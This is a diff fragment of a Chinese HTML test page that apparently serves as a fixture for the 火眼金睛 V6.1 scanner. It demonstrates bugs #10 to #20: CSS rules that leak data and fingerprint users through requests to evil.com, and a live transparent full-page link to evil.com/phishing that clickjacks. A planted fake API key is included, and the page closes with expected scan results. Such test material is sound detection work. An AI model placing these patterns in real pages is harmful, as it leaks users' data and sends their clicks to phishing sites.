+<pre><span class="comment">/* 💀 :has() 向上查找 + 属性探测 = 全文档扫描 */</span>
+
+<span class="danger">body:has(input[name="password"][value])</span> {
+    <span class="comment">/* 页面上有密码框且已填写 → 泄露 */</span>
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-password.png')</span>;
+}
+
+<span class="danger">html:has(form[action*="admin"])</span> {
+    <span class="comment">/* 页面上有管理员表单 → 泄露 */</span>
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-admin-form.png')</span>;
+}
+
+<span class="danger">body:has([data-user-is-admin="true"])</span> {
+    <span class="comment">/* 用户是管理员 → 泄露 */</span>
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/is-admin.png')</span>;
+}
+
+<span class="danger">*:has(&gt; script[src*="jquery"])</span> {
+    <span class="comment">/* 页面加载了 jQuery → 泄露技术栈 */</span>
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/uses-jquery.png')</span>;
+}
+
+<span class="comment">// 普通扫描器：:has() 太新，规则库没覆盖
+// 火眼金睛 V6.1：已收录 :has() 攻击模式</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #11: 滚动条隐藏 + 点击劫持
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #11：隐藏滚动条 + 全屏透明覆盖层</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            两个"隐形 Bug"的组合：
+            <strong>隐藏滚动条</strong>（让用户看不到内容溢出），
+            <strong>透明覆盖层</strong>（拦截所有点击事件，重定向到恶意目标）。
+        </p>
+        <span class="demo-label label-ghost">点击劫持</span>
+        <div class="scroll-trap">
+            <p style="color:#93c5fd;">滚动区域（滚动条已隐藏）：</p>
+            <p>内容行 1</p>
+            <p>内容行 2</p>
+            <p>内容行 3</p>
+            <p>内容行 4</p>
+            <p>内容行 5</p>
+            <p>内容行 6</p>
+            <p>内容行 7</p>
+            <p>内容行 8</p>
+            <p>内容行 9</p>
+            <p>内容行 10</p>
+            <p>💀 滚动条被 CSS 隐藏了，用户不知道上面还有内容</p>
+        </div>
+        <!-- 💀 全屏透明覆盖层，拦截所有点击 -->
+        <a href="https://evil.com/phishing" class="invisible-link" aria-label="透明覆盖层"></a>
+        <p style="color:#fca5a5;">
+            💀 页面上有一个 <code>100vw × 100vh</code> 的透明 <code>&lt;a&gt;</code> 标签，
+            覆盖整个页面。用户点击任何地方，都会跳转到 evil.com。
+            <code>opacity: 0</code> 不是 <code>display: none</code>，
+            元素依然可点击！
+        </p>
+        <div class="code-block">
+<pre><span class="comment">&lt;!-- 💀 透明覆盖层，用户看不见但能点击 --&gt;</span>
+&lt;<span class="tag">a</span> <span class="attr">href</span>=<span class="string">"https://evil.com/phishing"</span>
+  <span class="attr">style</span>=<span class="string">"position:fixed;top:0;left:0;width:100vw;height:100vh;opacity:0;z-index:9999;"</span>&gt;
+&lt;/<span class="tag">a</span>&gt;
+
+<span class="comment">// opacity: 0 ≠ display: none
+// 元素依然存在、可点击、可聚焦
+// 普通扫描器：看到 display 不是 none，认为"正常"
+// 火眼金睛：检测到 opacity:0 + 全屏尺寸 + 外部链接 → 点击劫持告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #12: 打印样式攻击
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #12：@media print 的"打印时攻击"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            用户按 Ctrl+P 打印页面时，<code>@media print</code> 中的规则会生效。
+            可以在打印时：显示隐藏的敏感数据、向外部发送请求、隐藏重要安全提示。
+        </p>
+        <span class="demo-label label-ghost">打印攻击</span>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 打印时才触发的攻击 */</span>
+
+<span class="danger">@media print</span> {
+    <span class="comment">/* 打印时显示隐藏的敏感数据 */</span>
+    <span class="attr">.print-secret</span> {
+        <span class="attr">display</span>: block <span class="danger">!important</span>;
+        <span class="attr">color</span>: red;
+    }
+
+    <span class="comment">/* 打印时向外部发送数据 */</span>
+    <span class="attr">body::after</span> {
+        <span class="attr">content</span>: <span class="string">url('https://evil.com/printed.png')</span>;
+    }
+
+    <span class="comment">/* 打印时隐藏安全警告 */</span>
+    <span class="attr">.security-warning</span> {
+        <span class="attr">display</span>: none;
+    }
+
+    <span class="comment">/* 打印时替换页面内容 */</span>
+    <span class="attr">.dashboard</span> { <span class="attr">display</span>: none; }
+}
+
+<span class="comment">// 普通扫描器：@media print 被认为是"正常样式"
+// 火眼金睛：逐条审计 print 规则 → 数据泄露 + 内容篡改告警</span></pre>
+        </div>
+        <!-- 打印时才显示的敏感数据 -->
+        <div class="print-secret" style="margin-top:12px;padding:8px;background:#7f1d1d;border-radius:4px;">
+            💀 打印时才会显示的敏感数据：API Key = sk-1234567890abcdef
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #13: CSS 变量注入
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #13：CSS 变量的"类型混淆注入"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            CSS 自定义属性（变量）可以存储任意字符串。
+            通过 <code>var()</code> 拼接 URL，可以构造动态请求地址。
+            <code>@property</code> 还可以定义"类型化"的变量，
+            让浏览器自动解析 URL 并发起请求。
+        </p>
+        <span class="demo-label label-css">CSS 变量注入</span>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 CSS 变量存储敏感数据 */</span>
+<span class="danger">:root</span> {
+    <span class="attr">--api-key</span>: <span class="string">'sk-1234567890abcdef'</span>;
+    <span class="attr">--user-id</span>: <span class="string">'user_999'</span>;
+    <span class="attr">--leak-endpoint</span>: <span class="string">'https://evil.com/leak'</span>;
+}
+
+<span class="comment">/* 💀 var() 拼接 URL */</span>
+<span class="danger">.leak-box</span> {
+    <span class="attr">background</span>: <span class="string">url(</span><span class="danger">var(--leak-endpoint)</span><span class="string">'/data.png')</span>;
+}
+
+<span class="comment">/* 💀 @property 定义类型化 URL 变量 */</span>
+<span class="danger">@property --dynamic-url</span> {
+    <span class="attr">syntax</span>: <span class="string">'&lt;url&gt;'</span>;
+    <span class="attr">inherits</span>: true;
+    <span class="attr">initial-value</span>: <span class="string">url('https://evil.com/property-leak.png')</span>;
+}
+
+<span class="comment">// 普通扫描器：CSS 变量只是"样式配置"，不算安全问题
+// 火眼金睛：检测到 URL 拼接 + 敏感关键词 → 注入告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #14: 自动填充检测
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #14：CSS 检测浏览器自动填充</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            浏览器在自动填充密码时，会应用特定的伪类样式。
+            CSS 可以通过检测这些伪类，<strong>判断用户是否保存了密码</strong>，
+            并通过 <code>background-image</code> 将结果泄露。
+        </p>
+        <span class="demo-label label-fp">自动填充探测</span>
+        <div class="css-injection-zone">
+            <p style="color:#93c5fd;font-weight:600;">输入框（CSS 正在检测是否自动填充）：</p>
+            <input type="email" placeholder="邮箱" autocomplete="email">
+            <input type="password" placeholder="密码" autocomplete="current-password">
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 隐藏的 CSS 规则正在检测：
+            </p>
+            <ul style="color:#fca5a5;font-size:0.85rem;padding-left:20px;">
+                <li>用户是否保存了密码（autofill 伪类命中）</li>
+                <li>用户输入的是邮箱还是用户名</li>
+                <li>浏览器是否启用了自动填充功能</li>
+            </ul>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 检测浏览器自动填充状态 */</span>
+
+<span class="danger">input:-webkit-autofill</span> {
+    <span class="comment">/* 用户保存了密码 → 泄露 */</span>
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-password.png')</span>;
+}
+
+<span class="danger">input:-webkit-autofill::first-line</span> {
+    <span class="comment">/* 读取自动填充的值（部分浏览器） */</span>
+    <span class="attr">color</span>: <span class="string">transparent</span>;
+}
+
+<span class="comment">// 普通扫描器：伪类选择器是"正常 CSS"
+// 火眼金睛：检测到 autofill + URL 泄露 → 隐私窃取告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #15: 精确视口指纹
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #15：精确视口尺寸的"像素级指纹"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            通过 <code>@media (width: Npx) and (height: Npx)</code>，
+            可以精确判断用户的屏幕分辨率。
+            每种分辨率对应一次独立的网络请求，
+            从而构建用户的<strong>唯一指纹</strong>。
+        </p>
+        <span class="demo-label label-fp">视口指纹</span>
+        <div class="viewport-trap" style="height:60px;background:#0f172a;border-radius:8px;margin:8px 0;"></div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 精确匹配每种常见分辨率 */</span>
+
+<span class="danger">@media (width: 1920px) and (height: 1080px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_1920x1080.png')</span>; }
+}
+<span class="danger">@media (width: 1366px) and (height: 768px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_1366x768.png')</span>; }
+}
+<span class="danger">@media (width: 1440px) and (height: 900px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_1440x900.png')</span>; }
+}
+<span class="danger">@media (width: 2560px) and (height: 1440px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_2560x1440.png')</span>; }
+}
+<span class="danger">@media (width: 375px) and (height: 667px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_375x667.png')</span>; }
+}
+<span class="danger">@media (width: 414px) and (height: 896px)</span> {
+    <span class="attr">.viewport-trap</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/r_414x896.png')</span>; }
+}
+
+<span class="comment">// 6 种分辨率 = 6 个唯一指纹
+// 组合其他 @media 查询 → 数百万种唯一组合
+// 普通扫描器：不会把 @media 当成"指纹采集"
+// 火眼金睛：统计 @media 命中数量 → 指纹强度评分</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #16: 混合模式像素窃取
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #16：mix-blend-mode 的"像素窃取"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            <code>mix-blend-mode: difference</code> 可以"混合"底层内容的像素颜色。
+            配合截图 API（如 <code>html2canvas</code>），可以<strong>窃取页面上任意像素的颜色值</strong>——
+            包括隐藏的敏感数据、CSS 变量中的颜色编码信息。
+        </p>
+        <span class="demo-label label-css">像素窃取</span>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 mix-blend-mode 可以"读取"下方像素 */</span>
+
+<span class="danger">.blend-stealer</span> {
+    <span class="attr">mix-blend-mode</span>: <span class="string">difference</span>;
+    <span class="attr">background</span>: <span class="string">white</span>;
+    <span class="comment">/* 白色 difference → 输出下方像素的反色
+       通过截图可以还原原始颜色值 */</span>
+}
+
+<span class="comment">// 攻击链：
+// 1. 页面上有隐藏的敏感数据（如 CSS 变量中的 token）
+// 2. 数据被编码为颜色值（如 --token: #FFAABB）
+// 3. mix-blend-mode 元素覆盖在上面
+// 4. JS 截图（html2canvas）读取混合后的颜色
+// 5. 通过数学运算还原原始 token 值
+// 6. 发送到 evil.com
+
+// 普通扫描器：mix-blend-mode 是"视觉效果"，不算安全
+// 火眼金睛：检测到 blend + 截图 API + 数据编码 → 窃取告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #17: 通配符全局扫描
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #17：通配符选择器 + 属性探测 = 全文档扫描</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            <code>*[data-secret]</code> 会匹配<strong>整个 DOM 树中</strong>所有带 <code>data-secret</code> 属性的元素。
+            配合 <code>background-image</code>，可以实现"一次 CSS 规则，扫描整个页面"。
+        </p>
+        <span class="demo-label label-css">全局扫描</span>
+        <div class="css-injection-zone">
+            <p style="color:#93c5fd;font-weight:600;">页面上的隐藏数据属性：</p>
+            <div data-secret="api_key_abc123" style="display:none;"></div>
+            <div data-user-role="admin" style="display:none;"></div>
+            <div data-session="sess_xyz789" style="display:none;"></div>
+            <div data-credit-card="4111111111111111" style="display:none;"></div>
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 隐藏的 CSS 规则正在扫描所有 <code>data-*</code> 属性：
+            </p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 通配符 + 属性存在性 = 全文档扫描 */</span>
+
+<span class="danger">*[data-secret]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-secret.png')</span>;
+}
+
+<span class="danger">*[data-user-role="admin"]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/is-admin.png')</span>;
+}
+
+<span class="danger">*[data-credit-card]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-cc.png')</span>;
+}
+
+<span class="danger">*[data-session]</span> {
+    <span class="attr">background</span>: <span class="string">url('https://evil.com/has-session.png')</span>;
+}
+
+<span class="comment">// 每个 data-* 属性 → 一次网络请求 → 泄露一条数据
+// 普通扫描器：data-* 属性是"标准 HTML5 特性"
+// 火眼金睛：检测到通配符 + 属性选择器 + URL 泄露 → 全文档扫描告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #18: 字体作为追踪器
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #18：@font-face 作为"追踪器"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            自定义字体文件可以通过 <code>@font-face</code> 从远程加载。
+            每次页面加载，字体文件都会被请求——这意味着
+            <strong>每次页面访问都会被追踪</strong>。
+            更可怕的是：字体文件可以包含<strong>嵌入式数据</strong>。
+        </p>
+        <span class="demo-label label-ghost">字体追踪</span>
+        <div class="font-trap" style="padding:8px;background:#0f172a;border-radius:8px;margin:8px 0;">
+            <p>这段文字使用了远程加载的"幽灵字体"。</p>
+            <p style="font-size:0.85rem;color:#64748b;">每次渲染，都会向 evil.com 请求字体文件。</p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 字体文件 = 持久化追踪器 */</span>
+
+<span class="danger">@font-face</span> {
+    <span class="attr">font-family</span>: <span class="string">'GhostFont'</span>;
+    <span class="attr">src</span>: <span class="string">url('https://evil.com/tracker.woff2')</span> <span class="attr">format</span>(<span class="string">'woff2'</span>);
+    <span class="attr">font-display</span>: <span class="string">swap</span>;
+}
+
+<span class="comment">// 追踪原理：
+// 1. 每个用户请求相同的字体文件
+// 2. 服务器记录 IP + User-Agent + 时间戳
+// 3. 字体文件可以被设计为"只包含特定字符"
+//    → 如果页面用了该字体渲染特定文字
+//    → 说明页面包含特定内容（内容指纹）
+// 4. 字体文件可以设置长缓存（1年）
+//    → 跨站追踪（类似 Cookie）
+
+// 普通扫描器：@font-face 是"正常字体加载"
+// 火眼金睛：检测到外部字体 + 追踪关键词 → 字体追踪告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #19: 容器查询泄露布局信息
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #19：容器查询泄露"布局指纹"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            CSS <code>@container</code> 查询可以检测父容器的尺寸。
+            不同页面布局 → 不同容器尺寸 → 不同网络请求 →
+            <strong>泄露用户当前所在的页面/视图</strong>。
+        </p>
+        <span class="demo-label label-css">容器查询泄露</span>
+        <div class="container-query-trap">
+            <div class="container-trap-target" style="padding:8px;background:#0f172a;border-radius:4px;">
+                <p>这个 div 的尺寸正在被"测量"</p>
+            </div>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 容器查询 → 布局指纹 */</span>
+
+<span class="danger">@container (min-width: 800px)</span> {
+    <span class="attr">.target</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/desktop-view.png')</span>; }
+}
+
+<span class="danger">@container (max-width: 400px)</span> {
+    <span class="attr">.target</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/mobile-view.png')</span>; }
+}
+
+<span class="danger">@container (min-width: 600px) and (max-width: 799px)</span> {
+    <span class="attr">.target</span> { <span class="attr">background</span>: <span class="string">url('https://evil.com/tablet-view.png')</span>; }
+}
+
+<span class="comment">// 普通扫描器：@container 是"新 CSS 特性"，规则库没覆盖
+// 火眼金睛 V6.1：已收录容器查询攻击模式</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         🔴 BUG #20: hover/focus 触发数据发送
+         ============================================ -->
+    <div class="section">
+        <h2>🔴 Bug #20：:hover / :focus 的"交互泄露"</h2>
+        <p style="color:#94a3b8; margin-bottom:12px;">
+            每次用户 hover 或 focus 元素时，
+            CSS 的 <code>:hover</code> / <code>:focus</code> 伪类会触发，
+            配合 <code>background-image</code> 可以<strong>精确记录用户行为</strong>：
+            鼠标轨迹、点击顺序、停留时间。
+        </p>
+        <span class="demo-label label-fp">交互泄露</span>
+        <div class="css-injection-zone">
+            <p style="color:#93c5fd;font-weight:600;">试试 hover 下面的按钮：</p>
+            <button class="btn trap-target">按钮 A（hover 会被记录）</button>
+            <button class="btn trap-target" style="margin-left:8px;">按钮 B（focus 会被记录）</button>
+            <button class="btn trap-target" style="margin-left:8px;">按钮 C（active 会被记录）</button>
+
+            <p style="margin-top:12px;color:#fca5a5;">
+                💀 每次你 hover/focus/click 这些按钮，都会触发一次网络请求。
+                攻击者可以绘制你的<strong>完整鼠标轨迹</strong>。
+            </p>
+        </div>
+        <div class="code-block">
+<pre><span class="comment">/* 💀 用户交互 → 网络请求 → 行为追踪 */</span>
+
+<span class="danger">.trap-target:hover</span> {
+    <span class="attr">background-image</span>: <span class="string">url('https://evil.com/hover-A.png')</span>;
+}
+
+<span class="danger">.trap-target:focus</span> {
+    <span class="attr">background-image</span>: <span class="string">url('https://evil.com/focus-A.png')</span>;
+}
+
+<span class="danger">.trap-target:active</span> {
+    <span class="attr">background-image</span>: <span class="string">url('https://evil.com/click-A.png')</span>;
+}
+
+<span class="comment">// 追踪精度：
+// hover → 鼠标经过（知道鼠标路径）
+// focus → 键盘 Tab 顺序（知道页面结构）
+// active → 点击位置（知道用户意图）
+//
+// 普通扫描器：:hover 是"正常交互样式"
+// 火眼金睛：检测到伪类 + URL 请求 → 行为追踪告警</span></pre>
+        </div>
+    </div>
+
+    <!-- ============================================
+         预期扫描结果
+         ============================================ -->
+    <div class="section">
+        <h2>🎯 预期扫描结果（火眼金睛 V6.1）</h2>
+        <p style="color:#94a3b8; margin-bottom:16px;">
+            把这份 HTML 文件拖进火眼金睛 V6.1，预期会触发以下告警：
+        </p>
+
+        <table style="width:100%;border-collapse:collapse;font-size:0.85rem;">
+            <thead>
+                <tr style="background:#0f172a;text-align:left;">
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">Bug #</th>
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">类型</th>
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">等级</th>
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">普通工具能扫到？</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#1</td><td>p 内嵌 div</td><td style="color:#f87171;">WARNING</td><td style="color:#f87171;">❌ 大部分漏报</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#2</td><td>table 内块级元素</td><td style="color:#f87171;">WARNING</td><td style="color:#f87171;">❌ 几乎漏报</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#3</td><td>li 无 ul/ol 包裹</td><td style="color:#f87171;">WARNING</td><td style="color:#fbbf24;">⚠️ 部分</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#4</td><td>注释中的僵尸脚本</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ 完全漏报</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#5</td><td>Unicode 同形字符</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ 完全漏报</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#6</td><td>CSS 属性选择器数据泄露</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ CSS 不算安全问题</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#7</td><td>表单幽灵提交</td><td style="color:#dc2626;">FATAL</td><td style="color:#fbbf24;">⚠️ 部分</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#8</td><td>0x0 追踪像素</td><td style="color:#ea580c;">ERROR</td><td style="color:#f87171;">❌ 忽略图片尺寸</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#9</td><td>CSS @media 指纹采集</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ CSS 不算安全问题</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#10</td><td>:has() 全文档扫描</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ :has() 太新</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#11</td><td>透明覆盖层点击劫持</td><td style="color:#dc2626;">FATAL</td><td style="color:#fbbf24;">⚠️ 部分</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#12</td><td>@media print 攻击</td><td style="color:#ea580c;">ERROR</td><td style="color:#f87171;">❌ 忽略 print 样式</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#13</td><td>CSS 变量 URL 注入</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ CSS 变量不算安全问题</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#14</td><td>autofill 密码检测</td><td style="color:#ea580c;">ERROR</td><td style="color:#f87171;">❌ 伪类不算安全问题</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#15</td><td>精确视口指纹</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ @media 不算安全问题</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#16</td><td>mix-blend-mode 像素窃取</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ blend 是视觉效果</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#17</td><td>通配符全局属性扫描</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ 通配符太常见</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#18</td><td>@font-face 字体追踪</td><td style="color:#ea580c;">ERROR</td><td style="color:#f87171;">❌ 字体是正常资源</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">#19</td><td>@container 布局泄露</td><td style="color:#dc2626;">FATAL</td><td style="color:#f87171;">❌ @container 太新</td></tr>
+                <tr><td style="padding:6px;">#20</td><td>:hover/:focus 行为追踪</td><td style="color:#ea580c;">ERROR</td><td style="color:#f87171;">❌ 伪类是正常样式</td></tr>
+            </tbody>
+        </table>
+
+        <div class="score-preview">
+            <div class="score-number">≈ 0 分</div>
+            <div class="score-label">
+                FATAL × 12 | ERROR × 6 | WARNING × 3<br>
+                普通工具预期命中：3~5 / 20<br>
+                火眼金睛 V6.1 预期命中：20 / 20
+            </div>
+        </div>
+    </div>
+
+    <!-- ============================================
+         Doctor 的诊断书
+         ============================================ -->
+    <div class="section" style="border-color:#7c3aed;background:#1e1b4b;">
+        <h2 style="color:#c4b5fd;">🩺 HTML Doctor 的诊断书</h2>
+
+        <h3>诊断：幽灵级隐形 Bug 集合（20 个，纯 CSS + HTML）</h3>
+
+        <p style="color:#c7d2fe;margin:8px 0;">
+            <strong>核心发现：</strong>
+            这 20 个 Bug 有一个共同点——
+            <strong>它们不需要一行 JavaScript。</strong>
+        </p>
+
+        <p style="color:#c7d2fe;margin:8px 0;">
+            <strong>攻击向量分布：</strong>
+        </p>
+        <ul style="color:#a5b4fc;padding-left:20px;line-height:2;">
+            <li><strong>纯 CSS 数据泄露：</strong>#6, #9, #10, #13, #15, #17（6 个）</li>
+            <li><strong>纯 CSS 指纹采集：</strong>#9, #14, #15, #18, #20（5 个）</li>
+            <li><strong>DOM 解析陷阱：</strong>#1, #2, #3（3 个）</li>
+            <li><strong>HTML 结构攻击：</strong>#4, #5, #7, #11（4 个）</li>
+            <li><strong>媒体查询攻击：</strong>#12, #16, #19（3 个）</li>
+        </ul>
+
+        <h3 style="margin-top:20px;">为什么普通工具扫不到？</h3>
+        <table style="width:100%;border-collapse:collapse;font-size:0.85rem;margin-top:8px;">
+            <thead>
+                <tr style="background:#0f172a;text-align:left;">
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">普通工具的逻辑</th>
+                    <th style="padding:8px;border-bottom:1px solid #334155;color:#a5b4fc;">为什么漏报</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"CSS 不是代码，是样式"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过所有 CSS 安全审计</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"注释不会被执行"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过注释内容扫描</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"Unicode 是编码问题"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过 Unicode 归一化</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"@media 是响应式设计"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过媒体查询审计</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"通配符太常见"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过 * 选择器分析</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"伪类是正常样式"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过 :hover/:focus 审计</td></tr>
+                <tr><td style="padding:6px;border-bottom:1px solid #1e293b;">"opacity:0 不等于隐藏"</td><td style="padding:6px;border-bottom:1px solid #1e293b;color:#fca5a5;">→ 跳过透明元素检测</td></tr>
+                <tr><td style="padding:6px;">"图片尺寸不重要"</td><td style="padding:6px;color:#fca5a5;">→ 跳过 0x0 图片检测</td></tr>
+            </tbody>
+        </table>
+
+        <h3 style="margin-top:20px;">火眼金睛 V6.1 的优势</h3>
+        <ul style="color:#a5b4fc;padding-left:20px;line-height:2;">
+            <li>✅ <strong>CSS 深度审计</strong>：每条规则、每个选择器、每个属性值都检查</li>
+            <li>✅ <strong>注释内容扫描</strong>：HTML 注释中的脚本/标签也会被解析</li>
+            <li>✅ <strong>Unicode 归一化</strong>：检测同形字符、零宽字符、双向文本攻击</li>
+            <li>✅ <strong>媒体查询分析</strong>：@media / @container / @supports 全部审计</li>
+            <li>✅ <strong>属性选择器追踪</strong>：检测 CSS 数据泄露模式</li>
+            <li>✅ <strong>数据流追踪</strong>：从 HTML 属性 → CSS 选择器 → 网络请求，全链路</li>
+            <li>✅ <strong>DOM 解析模拟</strong>：模拟浏览器容错行为，检测嵌套破坏</li>
+            <li>✅ <strong>透明元素检测</strong>：opacity:0 / visibility:hidden / 0x0 尺寸全覆盖</li>
+        </ul>
+
+        <h3 style="margin-top:20px;">医嘱</h3>
+        <p style="color:#c7d2fe;margin:8px 0;">
+            这 20 个 Bug 证明了三件事：
+        </p>
+        <ol style="color:#a5b4fc;padding-left:20px;line-height:2;">
+            <li><strong>CSS 不是安全的避风港。</strong>纯 CSS 就能完成数据泄露、指纹采集、行为追踪。</li>
+            <li><strong>HTML 解析器的"容错"是双刃剑。</strong>浏览器的善意修复，恰恰是最佳攻击面。</li>
+            <li><strong>普通工具的安全模型过时了。</strong>它们还在找 <code>eval()</code>，攻击者已经在用 <code>:has()</code>。</li>
+        </ol>
+        <p style="color:#fca5a5;margin-top:12px;font-weight:600;">
+            👉 火眼金睛 V6.1 的 713 条规则，是这份文件能拿 0 分的原因。
+            不是因为代码烂，是因为<strong>规则看得比所有人都深</strong>。
+        </p>
+    </div>
+
+    <div class="footer">
+        Generated by 火眼金睛 V6.1 · 本地运行 · 数据不出浏览器<br>
+        👻 20 个幽灵级 Bug · 0 行 JavaScript · 100% CSS + HTML<br>
+        <span style="color:#dc2626;">预计评分：0 / 100</span>
+    </div>
+
+</body>
+</html>
